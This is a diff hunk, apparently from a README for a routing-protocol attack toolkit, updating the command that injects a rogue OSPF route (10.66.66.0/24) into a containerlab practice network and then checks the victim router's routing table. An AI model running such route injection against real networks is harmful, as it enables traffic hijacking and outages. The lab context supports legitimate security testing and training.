@@ -46,7 +46,7 @@ cd playground/containerlab/ospf
 ./deploy.sh        # prints the exact attack commands for this lab
 
 # from routopsy-toolkit/, attack it:
-sudo .venv/bin/python main.py --interface clabospf --protocol ospf --inject 10.66.66.0/24 --target 10.10.10.1
+sudo -E uv run routopsy --interface clabospf --protocol ospf --inject 10.66.66.0/24 --target 10.10.10.1
 
 # confirm the injected route on the victim:
 sudo docker exec clab-routopsyospf-r1 vtysh -c "show ip route ospf"
